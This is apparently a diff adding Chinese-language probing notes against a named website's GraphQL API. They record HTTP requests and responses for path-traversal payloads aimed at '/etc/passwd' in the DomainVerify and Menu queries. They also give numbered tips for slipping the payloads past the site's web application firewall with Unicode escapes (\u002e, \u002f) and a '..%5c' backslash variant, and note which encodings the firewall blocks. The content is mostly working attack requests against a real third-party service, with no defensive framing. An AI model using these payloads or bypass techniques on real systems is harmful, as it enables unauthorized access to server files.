@@ -1,0 +1,19 @@
+POST https://666.dsyule1170.com/APIV2/GraphQL?l=zh-cn&pf=web&udid=qa1171
+Content-Type: application/json
+
+{"query":"{ DomainVerify(domain:\"666\\u002edsyule1170\\u002ecom\"){result message} }"}
+→ 200 {"data":{"DomainVerify":{"result":"Valid","message":"您所验证连结为真实安全网域名，请放心使用。"}}}
+
+对照：
+- domain:"../../../../etc/passwd"            → 403 (origin WAF, zh-Hant 页)
+- domain:"\u002e\u002e\u002f\u002e\u002e\u002fetc\u002fpasswd" → 200 {"result":"NotUrl","message":"请输入正确的网址"}（payload 已进 resolver）
+
+同理可用：
+- Menu(menu_key:"\u002e\u002e\u002f...")        → 200 MenuNode
+- 变量/别名形态：{"query":"query($k:String){Menu(menu_key:$k){__typename}}","variables":{"k":"\u002e\u002e\u002f..."}}  （变量里同样可转义）
+
+绕过要点：
+1) 只编码需要隐藏的字符：. → \u002e，/ → \u002f；字母数字保持原样可减少误触发。
+2) 不要整串数字转义（\u0036 系列实测被 WAF 403）。
+3) query string 里 ../ 会被拦，但反斜杠 ..%5c 可过 WAF（Linux 后端无意义，仅作对照）。
+4) 该端点 GET ?query= 不支持（9997），必须 POST JSON。
